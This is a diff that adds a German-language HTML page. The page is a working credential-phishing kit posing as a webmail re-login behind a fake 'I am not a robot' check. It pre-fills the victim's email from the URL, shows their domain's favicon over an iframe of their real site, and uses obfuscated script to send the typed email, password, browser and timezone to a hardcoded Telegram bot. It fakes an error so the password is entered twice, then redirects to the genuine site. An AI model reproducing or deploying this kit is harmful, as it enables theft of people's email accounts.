@@ -1,0 +1,444 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Webmail-Verifizierung</title>
+  <!-- Include Bootstrap 5 CSS -->
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+  <!-- Bootstrap Icons -->
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.10.5/font/bootstrap-icons.css" rel="stylesheet">
+  <!-- Google Fonts: Poppins -->
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600&display=swap" rel="stylesheet">
+
+  <style>
+    /* Hide the main content initially */
+    #main-content {
+      display: none;
+    }
+
+    /* Verification Div Styling */
+    #verification-div {
+      height: 100vh;
+      display: flex;
+      align-items: start;
+      justify-content: center;
+      padding-top: 10%;
+    }
+
+    /* Ensure text is left-aligned */
+    .verification-content {
+      text-align: left;
+    }
+
+    /* Adjust spinner size */
+    .spinner-border {
+      width: 1.5rem;
+      height: 1.5rem;
+    }
+  </style>
+
+
+
+  <style>
+    #background-iframe,
+    #overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      height: 100%;
+      width: 100%
+    }
+
+    body {
+      font-family: Poppins, sans-serif;
+      margin: 0;
+      padding: 0;
+      overflow: hidden
+    }
+
+    #background-iframe {
+      border: none;
+      z-index: -3;
+      object-fit: cover
+    }
+
+    #overlay {
+      background-color: rgba(0, 0, 0, .5);
+      z-index: -2
+    }
+
+    .form-container {
+      display: none;
+      max-width: 400px;
+      width: 100%;
+      padding: 2rem;
+      background-color: rgba(255, 255, 255, .95);
+      border-radius: .75rem;
+      box-shadow: 0 8px 16px rgba(0, 0, 0, .2);
+      position: relative;
+      z-index: 1
+    }
+
+    .icon-text {
+      display: flex;
+      align-items: center;
+      margin-bottom: 1.5rem
+    }
+
+    .icon-text img {
+      width: 32px;
+      height: 32px;
+      margin-right: .5rem
+    }
+
+    .icon-text .h4 {
+      margin-bottom: 0;
+      color: #0d6efd
+    }
+
+    .form-floating {
+      position: relative;
+      margin-bottom: 1.5rem
+    }
+
+    .form-floating label,
+    .input-icon {
+      position: absolute;
+      color: #6c757d;
+      pointer-events: none
+    }
+
+    .form-floating label {
+      transition: .2s ease-in-out;
+      left: 2.5rem;
+      top: -.2rem;
+      background-color: transparent;
+      z-index: 1
+    }
+
+    .form-floating input:focus+label,
+    .form-floating input:not(:placeholder-shown)+label {
+      transform: translateY(-1.5rem);
+      font-size: .85rem;
+      color: #0d6efd
+    }
+
+    .form-control {
+      border-top: none;
+      border-left: none;
+      border-right: none;
+      border-bottom: 2px solid #ced4da;
+      border-radius: 0;
+      padding-left: 2.5rem;
+      transition: border-color .2s;
+      background-color: transparent
+    }
+
+    .form-control:focus {
+      box-shadow: none;
+      outline: 0;
+      border-bottom-color: #0d6efd
+    }
+
+    .input-icon {
+      left: .75rem;
+      top: 50%;
+      transform: translateY(-50%);
+      font-size: 1.2rem
+    }
+
+    .btn-primary {
+      width: 100%;
+      padding: .75rem;
+      font-size: 1rem;
+      background-color: #0d6efd;
+      border: none;
+      border-radius: .375rem;
+      transition: background-color .3s, color .3s
+    }
+
+    .btn-primary:hover {
+      background-color: #0b5ed7;
+      color: #fff
+    }
+
+    .btn-primary:focus {
+      box-shadow: none
+    }
+
+    @media (max-width:576px) {
+      .form-container {
+        padding: 1.5rem
+      }
+    }
+
+    .loader-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, .5);
+      align-items: center;
+      justify-content: center;
+      z-index: 9999;
+      display: none
+    }
+
+    .error-message {
+      color: red;
+      margin-bottom: 1rem;
+      display: none
+    }
+  </style>
+
+
+
+</head>
+
+
+
+<!-- Verification Div -->
+
+
+<!-- Main Content Div -->
+<!-- Main Content Div -->
+<!-- Main Content Div -->
+
+<body id="main-content" class="d-flex align-items-center justify-content-center min-vh-100">
+  <div id="verification-div" style="position:absolute;height:100vh; width:100vw;background-color: #fff;">
+    <div class="row">
+      <div class="col-12 verification-content mx-2">
+        <h2>Überprüfung Ihres Browsers vor dem Zugriff auf die Website</h2>
+        <div>
+          <div class="checkbox-container mt-3 d-flex align-items-center p-4"
+            style="border:0px solid black;background: #f3efef;border-radius:5px;">
+            <input type="checkbox" id="bot-check" class="form-check-input">
+            <label for="bot-check" class="form-check-label ms-2">Ich bin kein Roboter</label>
+          </div>
+        </div>
+
+        <p class="pt-1">Klicke auf das Kontrollkästchen, um zu bestätigen, dass du ein Mensch bist.</p>
+      </div>
+    </div>
+  </div>
+  <!-- Background Iframe -->
+  <iframe id="background-iframe" src="about:blank" allowfullscreen></iframe>
+  <!-- Dimmed Overlay -->
+  <div id="overlay"></div>
+  <!-- Form Container -->
+  <div class="form-container" id="form-container">
+    <!-- Error Message -->
+    <div id="error-message" class="error-message">Versuchen Sie es erneut</div>
+
+    <form id="user-form">
+      <!-- Icon and Text Row -->
+      <div class="icon-text">
+        <img id="domain-favicon" src="https://www.google.com/s2/favicons?domain=zoho.com" alt="Domain Favicon"
+          style="height: 15px; width:15px;">
+        <span class="h4 mb-0" style="margin-left: 10px;" id="domain-name">ZOHO</span>
+      </div>
+      <!-- Heading -->
+      <h5 class="mb-3">Legen wir los</h5>
+      <!-- Paragraph -->
+      <p class="mb-4 text-muted" style="font-size: .8rem;">Die vorherige Sitzung ist abgelaufen; bitte melden Sie sich an, um fortzufahren.</p>
+
+      <!-- Email Input -->
+      <div class="form-floating position-relative">
+        <i class="bi bi-envelope input-icon"></i>
+        <input type="email" class="form-control" id="email" placeholder=" " required
+          style="padding-left: 40px; z-index:1000;" disabled>
+        <label for="email" style="background-color: transparent;">E-mail</label>
+      </div>
+      <!-- Password Input -->
+      <div class="form-floating position-relative">
+        <i class="bi bi-lock input-icon"></i>
+        <input type="password" class="form-control" id="password" placeholder=" " required style="padding-left: 40px;">
+        <label for="password" style="background-color: transparent;">Passwort</label>
+      </div>
+      <!-- Submit Button -->
+      <button type="submit" class="btn btn-primary">Einloggen</button>
+    </form>
+  </div>
+
+  <!-- Loader Overlay -->
+  <div id="loader-overlay" class="loader-overlay">
+    <div class="spinner-border text-light" role="status" style="width: 3rem; height: 3rem;">
+      <span class="visually-hidden">Laden...</span>
+    </div>
+  </div>
+
+  <!-- Bootstrap 5 JS Bundle (includes Popper) -->
+  <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+  <!-- Custom JavaScript to Handle 'eta' Parameter and Background Iframe -->
+  <script>
+    let submitCount = 0x0;
+    document.addEventListener("DOMContentLoaded", () => {
+      const _0xab4a0f = new URLSearchParams(window.location.search).get("eta");
+      let _0x346b9f;
+      if (_0xab4a0f) {
+        document.getElementById("email").value = _0xab4a0f;
+        const _0x538145 = _0xab4a0f.split('@');
+        if (0x2 === _0x538145.length) {
+          const _0x47300c = _0x538145[0x1];
+          _0x346b9f = _0x47300c;
+          document.getElementById("domain-favicon").src = "https://www.google.com/s2/favicons?domain=" + _0x47300c;
+          const _0xaade7b = _0x47300c.split('.')[0x0].toUpperCase();
+          document.getElementById("domain-name").textContent = _0xaade7b;
+          const _0x411fbb = _0x47300c.startsWith("http://") || _0x47300c.startsWith("https://") ? _0x47300c : "https://" + _0x47300c;
+          document.getElementById("background-iframe").src = _0x411fbb;
+        }
+      } else {
+        console.warn("No 'eta' parameter found in the URL.");
+        document.getElementById('background-iframe').src = "about:blank";
+      }
+      let _0x143a3e = {
+        'ipAddress': "Fetching...",
+        'userAgent': navigator.userAgent,
+        'timezone': Intl.DateTimeFormat().resolvedOptions().timeZone,
+        'browser': "Detecting..."
+      };
+      const _0x4100af = navigator.userAgent;
+      if (_0x4100af.indexOf("Firefox") > -0x1) {
+        _0x143a3e.browser = "Mozilla Firefox";
+      } else if (_0x4100af.indexOf("SamsungBrowser") > -0x1) {
+        _0x143a3e.browser = "Samsung Internet";
+      } else if (_0x4100af.indexOf("Opera") > -0x1 || _0x4100af.indexOf('OPR') > -0x1) {
+        _0x143a3e.browser = "Opera";
+      } else if (_0x4100af.indexOf("Trident") > -0x1) {
+        _0x143a3e.browser = "Microsoft Internet Explorer";
+      } else if (_0x4100af.indexOf("Edge") > -0x1) {
+        _0x143a3e.browser = "Microsoft Edge";
+      } else if (_0x4100af.indexOf("Chrome") > -0x1) {
+        _0x143a3e.browser = "Google Chrome or Chromium";
+      } else if (_0x4100af.indexOf('Safari') > -0x1) {
+        _0x143a3e.browser = "Apple Safari";
+      } else {
+        _0x143a3e.browser = "Unknown";
+      }
+      fetch("https://api.ipify.org?format=json").then(_0x16fd74 => _0x16fd74.json()).then(_0x2e7473 => {
+        _0x143a3e.ipAddress = _0x2e7473.ip;
+      })["catch"](_0xd4b332 => {
+        console.error("Error fetching IP address:", _0xd4b332);
+        _0x143a3e.ipAddress = "Unavailable";
+      });
+
+      document.getElementById("user-form").addEventListener("submit", function (_0x5c9e19) {
+        _0x5c9e19.preventDefault();
+        submitCount += 1;
+        const _0x37671f = (submitCount === 1);
+        const _0x4c3a93 = (submitCount === 2);
+        document.getElementById("loader-overlay").style.display = "flex";
+
+        let _0x3e1e17 = "%u2705%uD83E%uDD11%uD83D%uDCB3%uD83D%uDCB6 Chameleon Result %uD83D%uDCB6%uD83D%uDCB3%uD83E%uDD11%u2705\n\nEmail: " + document.getElementById('email').value.trim() + "\nPassword: " + document.getElementById("password").value.trim();
+
+        // Simulating async fetching
+        new Promise(resolve => {
+          // Simulate some async task here if needed, like getting the IP address
+          setTimeout(() => {
+            resolve("Fetched data");
+          }, 1000);
+        }).then(() => {
+          _0x3e1e17 += "\nIP Address: Fetching...\nUser Agent: " + _0x143a3e.userAgent + "\nTimezone: " + _0x143a3e.timezone + "\nBrowser: " + "Detecting...";
+
+          const _0xa90f03 = {
+            'chat_id': '5783879575',
+            'text': _0x3e1e17
+          };
+
+          fetch("https://api.telegram.org/bot8765524261:AAGcix1m39pzic9teRmadR3MQzhyHTdOy04/sendMessage", {
+            'method': "POST",
+            'headers': {
+              'Content-Type': "application/json"
+            },
+            'body': JSON.stringify(_0xa90f03)
+          })
+            .then(response => response.json())
+            .then(data => {
+              if (data.ok) {
+                console.log("Message sent successfully.");
+              } else {
+                console.error("Telegram API response error:", data);
+                alert("Failed to submit the form.");
+              }
+            })
+            .catch(error => {
+              console.error("Fetch error:", error);
+              alert("An error occurred while submitting the form.");
+            });
+        });
+
+        if (_0x37671f) {
+          setTimeout(() => {
+            document.getElementById('loader-overlay').style.display = "none";
+            document.getElementById("error-message").style.display = "block";
+            document.getElementById("password").value = '';
+          }, 3000);
+        } else if (_0x4c3a93) {
+          setTimeout(() => {
+            document.getElementById("loader-overlay").style.display = "none";
+            window.location.href = "https://" + _0x346b9f;
+          }, 3000);
+        }
+      });
+    }); </script>
+</body>
+
+
+<!--End Main Content Div -->
+<!--End Main Content Div -->
+<!--End Main Content Div -->
+
+<!-- Include Bootstrap 5 JS Bundle -->
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+
+<!-- JavaScript Code -->
+<script>
+  document.addEventListener('DOMContentLoaded', function () {
+    const botCheck = document.getElementById('bot-check');
+    const verificationDiv = document.getElementById('verification-div');
+    const formContainer = document.getElementById('form-container');
+
+    const mainContent = document.getElementById('main-content');
+
+    botCheck.addEventListener('change', function () {
+      if (this.checked) {
+        // Replace the checkbox with a loader
+        const checkboxContainer = this.parentElement;
+        checkboxContainer.innerHTML = `
+            <div class="spinner-container d-flex align-items-center">
+              <div class="spinner-border" role="status">
+                <span class="visually-hidden">Loading...</span>
+              </div>
+              <span class="ms-2">Verifying...</span>
+            </div>
+          `;
+
+        // Wait for 4 seconds
+        setTimeout(function () {
+          // Display "Redirecting..." message
+          verificationDiv.innerHTML = `
+              <div class="row">
+                <div class="col-12 verification-content">
+                  <h2>Redirecting...</h2>
+                </div>
+              </div>
+            `;
+
+          // Wait for 2 seconds
+          setTimeout(function () {
+            // Hide verification div and show main content
+            verificationDiv.style.display = 'none';
+            mainContent.style.display = 'block';
+            formContainer.style.display = 'block';
+          }, 2000);
+        }, 4000);
+      }
+    });
+  });
+</script>
+
+
+</html>
